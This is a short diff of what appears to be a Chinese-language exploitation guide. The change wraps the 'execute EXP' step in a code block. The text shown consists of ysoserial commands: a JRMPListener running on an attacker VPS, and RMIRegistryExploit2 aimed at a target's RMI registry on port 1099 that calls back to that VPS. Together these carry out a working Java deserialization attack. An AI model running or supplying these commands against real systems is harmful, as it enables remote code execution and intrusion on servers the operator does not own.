@@ -193,5 +193,6 @@ java -cp ysoserial-0.0.6-SNAPSHOall.jar ysoserial.exploit.JRMPListener 12345 Com
 
 3、执行EXP
 
-java -cp ysoserial.jar ysoserial.exploit.RMIRegistryExploit2 target_ip 1099 vps_ip 12345'
-
+```
+java -cp ysoserial.jar ysoserial.exploit.RMIRegistryExploit2 target_ip 1099 vps_ip 12345
+```
